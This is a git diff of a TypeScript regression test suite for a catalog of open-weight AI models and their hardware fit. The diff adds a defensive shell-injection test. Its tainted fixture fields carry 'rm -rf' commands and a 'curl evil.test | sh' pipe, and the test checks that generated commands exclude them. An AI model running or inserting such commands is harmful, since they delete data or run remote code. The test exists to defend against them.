@@ -13,7 +13,15 @@ import { buildWorkbenchCommands } from "../commands";
 import { buildBlueprintLayout } from "../blueprint";
 import { buildHashRoute, parseHashRoute } from "../urlState";
 import { buildCompareItems } from "../compare";
-import { calcStorageBudget, DEFAULT_HW, fmtTB, fmtTbAsTiB, fmtTiB, HW_PRESETS } from "../presets";
+import {
+  calcStorageBudget,
+  DEFAULT_HW,
+  fmtTB,
+  fmtTbAsTiB,
+  fmtTiB,
+  HW_PRESET_BY_ID,
+  HW_PRESETS,
+} from "../presets";
 import { scanForbiddenApis, scanPublicLeaks } from "../privacyGuard";
 import type { CatalogRow, CatalogV3, TaxonomyV3 } from "../types";
 
@@ -27,32 +35,45 @@ const rowsById = Object.fromEntries(allRows.map((r) => [r.id, r]));
 const runnableRows = allRows.filter((r) => r.inf?.runnable);
 
 describe("Open-Weight Model Ark v3 Core Regression Suite", () => {
-  it("loads schema v3.0.0 with 434 items, 327 runnable, and 0 dangling arch families", () => {
+  it("satisfies dynamic catalog/taxonomy invariants with unique IDs, valid HTTPS URLs, and 0 dangling arch families", () => {
     expect(catalog.schemaVersion).toBe("3.0.0");
     expect(taxonomy.schemaVersion).toBe("3.0.0");
-    expect(allRows.length).toBe(434);
-    expect(runnableRows.length).toBe(327);
-    expect(Object.keys(taxonomy.engines).length).toBe(13);
-    expect(Object.keys(taxonomy.specDecoders).length).toBe(9);
-    expect(Object.keys(taxonomy.attentionKernels).length).toBe(10);
-    expect(Object.keys(taxonomy.archFamilies).length).toBe(41);
-    expect(taxonomy.roadmap.length).toBe(5);
-    expect(HW_PRESETS.length).toBe(25);
+    expect(catalog.sheets.map((s) => s.key)).toEqual(["s1", "s2", "s3", "s4"]);
 
+    expect(allRows.length).toBeGreaterThanOrEqual(400);
+    expect(allRows.length).toBe(catalog.stats.totalItems);
+    expect(runnableRows.length).toBeGreaterThanOrEqual(300);
+    expect(runnableRows.length).toBe(catalog.stats.runnableItems);
+
+    expect(Object.keys(taxonomy.engines).length).toBeGreaterThanOrEqual(10);
+    expect(Object.keys(taxonomy.specDecoders).length).toBeGreaterThanOrEqual(5);
+    expect(Object.keys(taxonomy.attentionKernels).length).toBeGreaterThanOrEqual(5);
+    expect(Object.keys(taxonomy.archFamilies).length).toBeGreaterThanOrEqual(30);
+    expect(taxonomy.roadmap.length).toBeGreaterThanOrEqual(4);
+    expect(HW_PRESETS.length).toBeGreaterThanOrEqual(20);
+
+    const uniqueIds = new Set(allRows.map((r) => r.id));
     const uniqueSlugs = new Set(allRows.map((r) => r.slug));
-    expect(uniqueSlugs.size).toBe(434);
+    expect(uniqueIds.size).toBe(allRows.length);
+    expect(uniqueSlugs.size).toBe(allRows.length);
 
+    let recomputedGb = 0;
     for (const r of allRows) {
+      expect(Number.isFinite(r.orig_gb) && r.orig_gb >= 0).toBe(true);
+      expect(r.link_url.startsWith("https://")).toBe(true);
+      expect(/[\r\n\x00-\x1f\x7f]/.test(r.model)).toBe(false);
+      recomputedGb += r.orig_gb;
       if (r.arch?.family) {
         expect(taxonomy.archFamilies[r.arch.family]).toBeDefined();
       }
     }
+    expect(Math.abs(recomputedGb - catalog.stats.totalOrigGb)).toBeLessThanOrEqual(0.05);
   });
 
-  it("evaluates all 25 presets x 434 items cleanly with 0 NaN/Infinity", () => {
+  it("evaluates all hardware presets x catalog cleanly with 0 NaN/Infinity", () => {
     for (const preset of HW_PRESETS) {
       const cnt = countRunnableForHw(allRows, preset.hw, taxonomy);
-      expect(cnt.total).toBe(327);
+      expect(cnt.total).toBe(runnableRows.length);
       expect(cnt.ok).toBeGreaterThan(0);
       for (const r of runnableRows) {
         const ev = evaluateModel(r, preset.hw, taxonomy);
@@ -63,7 +84,7 @@ describe("Open-Weight Model Ark v3 Core Regression Suite", () => {
     }
   });
 
-  it("runs 4-tier scenarios, quant matrix, Roofline perf, CLI & SVG blueprint across all 327 runnable models", () => {
+  it("runs 4-tier scenarios, quant matrix, Roofline perf, localhost-only CLI & SVG blueprint across all runnable models", () => {
     const scenarios = ["extreme", "sweet", "my_rig", "optimal"] as const;
     let totalMatrixRows = 0;
     let totalCmds = 0;
@@ -87,6 +108,9 @@ describe("Open-Weight Model Ark v3 Core Regression Suite", () => {
         }
         const cmds = buildWorkbenchCommands(r, cfg, perf, taxonomy);
         expect(cmds.length).toBeGreaterThan(0);
+        for (const c of cmds) {
+          expect(c.code.includes("0.0.0.0")).toBe(false);
+        }
         totalCmds += cmds.length;
       }
 
@@ -102,18 +126,44 @@ describe("Open-Weight Model Ark v3 Core Regression Suite", () => {
       }
     }
 
-    expect(totalMatrixRows).toBeGreaterThan(2000);
-    expect(totalCmds).toBeGreaterThan(1000);
-    expect(totalSvgs).toBe(327);
+    expect(totalMatrixRows).toBeGreaterThan(runnableRows.length * 4);
+    expect(totalCmds).toBeGreaterThan(runnableRows.length * 4);
+    expect(totalSvgs).toBeGreaterThanOrEqual(runnableRows.filter((r) => Boolean(r.arch?.family)).length);
+  });
+
+  it("neutralizes shell newline/metacharacter injection in generated CLI commands", () => {
+    const sample = runnableRows.find((r) => r.inf.role === "llm_moe")!;
+    const tainted: CatalogRow = {
+      ...sample,
+      model: "EvilModel\nrm -rf /tmp/x",
+      slug: "bad slug; rm -rf /",
+      link_txt: "org/repo; curl evil.test | sh",
+      link_url: "https://huggingface.co/safe-org/safe-model",
+    };
+    const cfg = resolveWorkbenchConfig(
+      tainted,
+      DEFAULT_HW,
+      { wbScenario: "my_rig", wbEngine: "vllm", wbQuantId: null, wbKv: null, wbSpec: null, wbAttn: "auto", wbPromptLen: 8192 },
+      taxonomy,
+    )!;
+    const cmds = buildWorkbenchCommands(tainted, cfg, estimatePerformance(tainted, cfg, taxonomy), taxonomy);
+    for (const c of cmds) {
+      expect(c.code).not.toMatch(/^\s*rm -rf/m);
+      expect(c.code).not.toContain("evil.test");
+      expect(c.code).not.toContain("; rm");
+    }
   });
 
   it("builds context-cliff curves, VS compare items, recommended stacks, and round-trips deep links", () => {
+    const rtx5090 = HW_PRESET_BY_ID["rtx5090"];
+    expect(rtx5090).toBeDefined();
+
     const sampleLlms = runnableRows.filter((r) => r.inf.role === "llm_moe").slice(0, 3);
     expect(sampleLlms.length).toBe(3);
 
     const cfg = resolveWorkbenchConfig(
       sampleLlms[0],
-      HW_PRESETS[3].hw, // rtx5090
+      rtx5090.hw,
       { wbScenario: "my_rig", wbEngine: null, wbQuantId: null, wbKv: null, wbSpec: null, wbAttn: "auto", wbPromptLen: 8192 },
       taxonomy,
     )!;
@@ -121,10 +171,10 @@ describe("Open-Weight Model Ark v3 Core Regression Suite", () => {
     expect(curve.length).toBeGreaterThanOrEqual(4);
     expect(curve.every((pt) => Number.isFinite(pt.decodeTps) && pt.decodeTps > 0)).toBe(true);
 
-    const vs = buildCompareItems(sampleLlms, HW_PRESETS[3].hw, taxonomy);
+    const vs = buildCompareItems(sampleLlms, rtx5090.hw, taxonomy);
     expect(vs.length).toBe(3);
 
-    const stacks = buildRecommendedStacks(allRows, HW_PRESETS[3].hw, new Set(["all"]), taxonomy);
+    const stacks = buildRecommendedStacks(allRows, rtx5090.hw, new Set(["all"]), taxonomy);
     expect(stacks.length).toBe(3);
     expect(stacks[0].items.length).toBeGreaterThan(0);
 
@@ -132,7 +182,7 @@ describe("Open-Weight Model Ark v3 Core Regression Suite", () => {
       view: "workbench",
       wbSlug: sampleLlms[0].slug,
       wbSubTab: "quants",
-      hw: HW_PRESETS[3].hw,
+      hw: rtx5090.hw,
       wbOverrides: { wbScenario: "sweet", wbQuantId: "nvfp4", wbSpec: "mtp", wbPromptLen: 32768 },
     });
     const parsed = parseHashRoute(hash, rowsById);
@@ -146,10 +196,10 @@ describe("Open-Weight Model Ark v3 Core Regression Suite", () => {
   });
 
   it("computes decimal TB vs binary TiB conversions and storage budget overflow accurately", () => {
-    // 24 TB HDD (decimal) = 21.83 TiB (OS/Windows display)
+    // Fixed fixtures independent of catalog item count changes
     expect(fmtTbAsTiB(24)).toBe("21.83");
-    expect(fmtTB(catalog.stats.totalOrigGb)).toBe("50.92");
-    expect(fmtTiB(catalog.stats.totalOrigGb)).toBe("46.31");
+    expect(fmtTB(50921.73)).toBe("50.92");
+    expect(fmtTiB(50921.73)).toBe("46.31");
 
     const fit = calcStorageBudget(23000, 24);
     expect(fit.selTb).toBeCloseTo(23.0, 4);
@@ -169,22 +219,30 @@ describe("Open-Weight Model Ark v3 Core Regression Suite", () => {
     expect(over.remainingTb).toBeCloseTo(-1.0, 4);
   });
 
-  it("passes strict zero-privacy-leak & zero-hardware-probing gates across data and source files", () => {
-    const catRaw = fs.readFileSync(path.join(APP_ROOT, "public/data/catalog.json"), "utf-8");
-    const taxRaw = fs.readFileSync(path.join(APP_ROOT, "public/data/taxonomy.json"), "utf-8");
-    expect(scanPublicLeaks(catRaw)).toEqual([]);
-    expect(scanPublicLeaks(taxRaw)).toEqual([]);
+  it("passes strict zero-privacy-leak & zero-hardware-probing gates (dot and bracket notation)", () => {
+    // Positive detection checks for dot & bracket hardware probing
+    expect(scanForbiddenApis("navigator.gpu")).toContain("navigator-gpu");
+    expect(scanForbiddenApis('navigator["gpu"]')).toContain("navigator-gpu");
+    expect(scanForbiddenApis("navigator['deviceMemory']")).toContain("navigator-device-memory");
+    expect(scanForbiddenApis('navigator["hardwareConcurrency"]')).toContain("navigator-hw-concurrency");
+    expect(scanPublicLeaks("/home/alice/secret")).toContain("local-unix-home");
 
-    // Scan all TS/TSX source files (excluding privacyGuard.ts itself) for forbidden hardware APIs & leaks
-    const srcDir = path.join(APP_ROOT, "src");
-    const walk = (dir: string): string[] =>
+    const dataDir = path.join(APP_ROOT, "public/data");
+    const walkFiles = (dir: string, re: RegExp): string[] =>
       fs.readdirSync(dir, { withFileTypes: true }).flatMap((ent) => {
         const full = path.join(dir, ent.name);
-        if (ent.isDirectory()) return walk(full);
-        if (/\.(ts|tsx)$/.test(ent.name) && ent.name !== "privacyGuard.ts") return [full];
-        return [];
+        if (ent.isDirectory()) return walkFiles(full, re);
+        return re.test(ent.name) ? [full] : [];
       });
-    for (const fp of walk(srcDir)) {
+
+    for (const fp of walkFiles(dataDir, /\.json$/)) {
+      const raw = fs.readFileSync(fp, "utf-8");
+      expect(scanPublicLeaks(raw), `Leak detected in ${fp}`).toEqual([]);
+    }
+
+    const srcDir = path.join(APP_ROOT, "src");
+    for (const fp of walkFiles(srcDir, /\.(ts|tsx)$/)) {
+      if (fp.endsWith("privacyGuard.ts") || fp.endsWith("core.test.ts")) continue;
       const txt = fs.readFileSync(fp, "utf-8");
       expect(scanForbiddenApis(txt), `Forbidden hardware probing API in ${fp}`).toEqual([]);
       expect(scanPublicLeaks(txt), `Forbidden public leak pattern in ${fp}`).toEqual([]);
